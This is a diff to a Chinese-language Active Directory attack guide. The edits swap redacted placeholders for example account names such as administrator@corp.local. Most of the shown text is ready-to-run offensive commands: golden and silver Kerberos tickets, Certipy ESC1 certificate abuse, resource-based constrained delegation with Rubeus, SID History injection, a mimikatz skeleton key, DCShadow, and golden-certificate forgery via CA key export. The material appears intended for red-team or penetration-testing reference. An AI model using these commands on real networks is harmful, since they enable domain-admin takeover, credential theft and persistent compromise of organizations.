@@ -344,7 +344,7 @@ hashcat -m 13100 spn.hashes wordlist.txt
 # 黄金票据（需要 krbtgt Hash，T1558.001）
 impacket-ticketer -nthash KRBTGT_HASH -domain-sid S-1-5-21-xxx -domain corp.local Administrator
 export KRB5CCNAME=Administrator.ccache
-impacket-psexec -k -no-pass corp.local/<EMAIL-REDACTED>
+impacket-psexec -k -no-pass corp.local/Administrator@dc.corp.local
 
 # 白银票据（需要目标服务 Hash，T1558.002）
 impacket-ticketer -nthash SERVICE_HASH -domain-sid S-1-5-21-xxx -domain corp.local -spn cifs/dc.corp.local user
@@ -418,7 +418,7 @@ ADCS 是 2024-2026 年**最高产的域提权面**：83% 的 AD 渗透在数小�
 
 ```bash
 # Certipy 5.1.0（支持 ESC1-ESC16 全谱检测与利用）
-certipy find -u <EMAIL-REDACTED> -p pass -dc-ip 10.0.0.1 -vulnerable -stdout
+certipy find -u user@corp.local -p pass -dc-ip 10.0.0.1 -vulnerable -stdout
 # 常见漏洞模板：
 # ESC1: 客户端认证 + 请求者可指定 SAN
 # ESC2: Any Purpose 模板（可伪造任意用途证书）
@@ -433,8 +433,8 @@ certipy find -u <EMAIL-REDACTED> -p pass -dc-ip 10.0.0.1 -vulnerable -stdout
 # ESC16: 新的证书映射绕过面
 
 # ESC1 利用（以域管身份申请证书）
-certipy req -u <EMAIL-REDACTED> -p pass -target 10.0.0.1 -ca 'CORP-CA' \
-  -template 'VulnTemplate' -upn '<EMAIL-REDACTED>' -out admin.pfx
+certipy req -u user@corp.local -p pass -target 10.0.0.1 -ca 'CORP-CA' \
+  -template 'VulnTemplate' -upn 'administrator@corp.local' -out admin.pfx
 # 用证书做 PKINIT 认证（无需域管密码）
 certipy auth -pfx admin.pfx -dc-ip 10.0.0.1 -domain corp.local
 # 输出 NTLM hash 后 PTH → DCSync
@@ -473,7 +473,7 @@ impacket-addcomputer corp.local/user:pass -computer-name 'evil$' \
 impacket-rbcd -delegate-to 'dc.corp.local' -delegate-from 'evil$' \
   corp.local/user:pass -action write -dc-ip 10.0.0.1
 Rubeus.exe s4u /user:evil$ /rc4:HASH /impersonateuser:administrator /msdsspn:host/dc.corp.local /ptt
-impacket-psexec -k -no-pass corp.local/<EMAIL-REDACTED>
+impacket-psexec -k -no-pass corp.local/administrator@dc.corp.local
 ```
 
 ### 6.3 信任关系攻击
@@ -483,7 +483,7 @@ impacket-psexec -k -no-pass corp.local/<EMAIL-REDACTED>
 nltest /domain_trusts /all_trusts
 impacket-getTGT corp.local/user:pass -dc-ip 10.0.0.1
 # 跨域/跨林横向（用当前域 TGT 访问对方域资源）
-impacket-psexec -k -no-pass corp.local/<EMAIL-REDACTED>
+impacket-psexec -k -no-pass corp.local/user@dc.child.corp.local
 # SID History 注入（跨域提权，需域管权限）
 mimikatz # kerberos::golden /user:evil /domain:corp.local /sid:S-1-5-21-xxx \
            /sids:S-1-5-21-yyy-512 /krbtgt:HASH /ptt   # 注入对方域 Domain Admins SID
@@ -689,7 +689,7 @@ mimikatz # misc::skeleton
 mimikatz # lsadump::dcshadow /object:user /attribute:userPassword /value:NewPass
 # 黄金证书（Certipy）
 certipy ca -ca 'CORP-CA' -backup -u administrator -p pass -dc-ip 10.0.0.1   # 导出 CA 私钥
-certipy forge -ca-pfx ca.pfx -upn <EMAIL-REDACTED> -subject 'CN=Administrator,CN=Users,DC=corp,DC=local'
+certipy forge -ca-pfx ca.pfx -upn administrator@corp.local -subject 'CN=Administrator,CN=Users,DC=corp,DC=local'
 ```
 
 ## 十、攻击模拟与自动化
